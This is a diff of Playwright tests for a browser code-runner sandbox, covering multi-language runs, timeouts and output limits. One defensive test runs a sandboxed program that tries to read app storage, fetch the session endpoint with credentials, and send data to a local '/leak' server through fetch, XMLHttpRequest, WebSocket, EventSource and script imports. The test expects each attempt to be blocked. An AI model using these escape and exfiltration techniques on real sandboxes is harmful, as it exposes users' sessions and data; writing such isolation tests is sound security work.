@@ -1,5 +1,8 @@
+import { createServer } from 'node:http';
+import type { AddressInfo } from 'node:net';
 import { expect, test, type Page } from '@playwright/test';
-import { LIMITS, RunnerResponse, type RunnerRequest } from '@codemark/contracts';
+import { LIMITS, RunnerResponse, type Language, type RunnerRequest } from '@codemark/contracts';
+import cases from '../packages/core/src/languages.cases.json' with { type: 'json' };
 
 const appOrigin = 'http://localhost:5173';
 const runnerOrigin = 'http://localhost:5174';
@@ -11,6 +14,7 @@ async function run(
   code: string,
   inputs: string[],
   timeLimitMs: number = LIMITS.timeLimitMs.default,
+  language?: Language,
 ): Promise<RunnerResponse> {
   const request: RunnerRequest = {
     type: 'run',
@@ -18,6 +22,7 @@ async function run(
     code,
     inputs,
     timeLimitMs,
+    language,
   };
 
   const response = await page.evaluate(
@@ -544,7 +549,7 @@ test('times out when Pyodide never loads', async ({ page }) => {
   expect(response).toMatchObject({
     type: 'error',
     code: 'RUNNER_CRASHED',
-    message: expect.stringContaining('Pyodide loading timed out'),
+    message: expect.stringContaining('The runner worker did not start in time'),
   });
 });
 
@@ -815,4 +820,173 @@ test('times out when clear.txt never responds', async ({ page }) => {
     code: 'RUNNER_CRASHED',
     message: expect.stringContaining('clear.txt timed out'),
   });
+});
+
+for (const c of cases) {
+  test(`runs ${c.language}: ${c.name}`, async ({ page }) => {
+    const response = await run(page, c.code, [c.input], 5000, c.language as Language);
+
+    expect(response).toMatchObject({
+      type: 'result',
+      results: [{ exitCode: c.exitCode, stdout: c.stdout, stderr: c.stderr, timedOut: false }],
+    });
+  });
+}
+
+test('stops an endless SQL query and runs the next input', async ({ page }) => {
+  const endless =
+    'WITH RECURSIVE n(i) AS (SELECT 1 UNION ALL SELECT i + 1 FROM n) SELECT count(*) FROM n, x';
+  const inputs = ['CREATE TABLE x(a); INSERT INTO x VALUES (1);', 'CREATE TABLE y(a);'];
+  const response = await run(page, endless, inputs, 1000, 'sql');
+
+  expect(response).toMatchObject({
+    results: [{ timedOut: true }, { exitCode: 1, stderr: 'SQL error: no such table: x\n' }],
+  });
+});
+
+test('runs every JavaScript input in a new worker', async ({ page }) => {
+  const code = 'globalThis.n = (globalThis.n ?? 0) + 1; console.log(n);';
+  const response = await run(page, code, ['', '', ''], 1000, 'javascript');
+
+  expect(response).toMatchObject({
+    results: [{ stdout: '1\n' }, { stdout: '1\n' }, { stdout: '1\n' }],
+  });
+});
+
+test('stops an endless JavaScript loop and runs the next input', async ({ page }) => {
+  const code = 'const line = readline();\nwhile (line === "hang");\nconsole.log(line);';
+  const response = await run(page, code, ['hang\n', 'ok\n'], 1000, 'javascript');
+
+  expect(response).toMatchObject({
+    results: [
+      { stdout: '', exitCode: -1, timedOut: true, durationMs: 1000 },
+      { stdout: 'ok\n', exitCode: 0, timedOut: false },
+    ],
+  });
+});
+
+test('cuts long JavaScript output by bytes', async ({ page }) => {
+  const code = "console.log('č'.repeat(9000)); console.error('ž'.repeat(9000));";
+  const response = await run(page, code, [''], 1000, 'javascript');
+  const kept = LIMITS.storedOutputBytes / 2;
+
+  expect(response).toMatchObject({
+    results: [{ exitCode: 0, stdout: 'č'.repeat(kept), stderr: 'ž'.repeat(kept) }],
+  });
+});
+
+test('a JavaScript program that breaks the runner has crashed, not timed out', async ({ page }) => {
+  const code = 'if (readline() === "break") String.prototype.slice = null; console.log(1);';
+  const response = await run(page, code, ['break\n', 'ok\n'], 1000, 'javascript');
+
+  expect(response).toMatchObject({
+    results: [
+      { stderr: 'The program crashed the runner.', exitCode: 1, timedOut: false },
+      { stdout: '1\n', exitCode: 0 },
+    ],
+  });
+});
+
+// Nothing stands between a JavaScript program and its worker, so the runner site's CSP and a new
+// worker each time are all that keep it in (SEC-7, SEC-8).
+test('keeps JavaScript away from the network, the app and the next submission', async ({
+  page,
+}) => {
+  const reached: string[] = [];
+  const server = createServer((request, response) => {
+    reached.push(request.url!);
+    response.setHeader('Access-Control-Allow-Origin', '*');
+    response.setHeader('Content-Type', 'text/javascript');
+    response.end('1');
+  }).listen(0);
+  const outside = `localhost:${(server.address() as AddressInfo).port}`;
+
+  // The runner ends the worker with the program. Here it lives until the program has posted what
+  // its tries gave, so a try that takes longer can't pass for a blocked one.
+  const frame = page.frame({ url: `${runnerOrigin}/` })!;
+  await frame.evaluate(() => {
+    const answers: unknown[] = [];
+    Object.assign(window, { answers });
+    window.Worker = class extends Worker {
+      constructor(url: string | URL, options?: WorkerOptions) {
+        super(url, options);
+        this.addEventListener('message', (event) => {
+          answers.push(event.data);
+          super.terminate();
+        });
+      }
+      override terminate() {}
+    };
+  });
+  const answerOf = async (program: string) => {
+    const code = `(async () => { ${program} })().then(postMessage, (e) => postMessage(String(e)));`;
+    expect(await run(page, code, [''], 1000, 'javascript')).toMatchObject({
+      results: [{ exitCode: 0, stderr: '' }],
+    });
+    return frame.evaluate(async () => {
+      const { answers } = window as unknown as { answers: unknown[] };
+      while (answers.length === 0) await new Promise((done) => setTimeout(done, 50));
+      return answers.pop();
+    });
+  };
+
+  try {
+    await page.evaluate((url) => fetch(url, { mode: 'no-cors' }), `http://${outside}/control`);
+
+    const tries = await answerOf(`
+      const app = '${appOrigin}/api/me', out = 'http://${outside}/leak';
+      const opens = (make) => new Promise((yes, no) => {
+        const it = make();
+        it.onopen = it.onmessage = yes;
+        it.onerror = () => no(new Error('refused'));
+      });
+      const tries = {
+        page: () => window.document,
+        appStorage: () => localStorage,
+        appSession: () => fetch(app, { credentials: 'include' }),
+        appWithoutCors: () => fetch(app, { credentials: 'include', mode: 'no-cors' }),
+        outside: () => fetch(out),
+        outsideWithoutCors: () => fetch(out, { mode: 'no-cors' }),
+        request: () => { const r = new XMLHttpRequest(); r.open('GET', out, false); r.send(); },
+        socket: () => opens(() => new WebSocket('ws://${outside}/leak')),
+        events: () => opens(() => new EventSource(out)),
+        module: () => import(out),
+        script: () => importScripts(out),
+        workerOfItsOwn: () =>
+          opens(() => new Worker(URL.createObjectURL(new Blob(['postMessage(1)'])))),
+      };
+      const results = {};
+      for (const [name, attempt] of Object.entries(tries))
+        results[name] = await (async () => attempt())().then(() => 'ESCAPED', () => 'blocked');
+      return results;`);
+    expect(tries).toEqual({
+      page: 'blocked',
+      appStorage: 'blocked',
+      appSession: 'blocked',
+      appWithoutCors: 'blocked',
+      outside: 'blocked',
+      outsideWithoutCors: 'blocked',
+      request: 'blocked',
+      socket: 'blocked',
+      events: 'blocked',
+      module: 'blocked',
+      script: 'blocked',
+      workerOfItsOwn: 'blocked',
+    });
+    expect(reached).toEqual(['/control']);
+
+    const left = await answerOf(`
+      await (await caches.open('left')).put('/left', new Response('secret'));
+      await (await navigator.storage.getDirectory()).getFileHandle('left', { create: true });
+      globalThis.left = 'secret';
+      return 'left';`);
+    expect(left).toBe('left');
+    const found = await answerOf(`
+      const files = [];
+      for await (const name of (await navigator.storage.getDirectory()).keys()) files.push(name);
+      return { files, caches: await caches.keys(), variable: globalThis.left ?? null };`);
+    expect(found).toEqual({ files: [], caches: [], variable: null });
+  } finally {
+    server.close();
+  }
 });
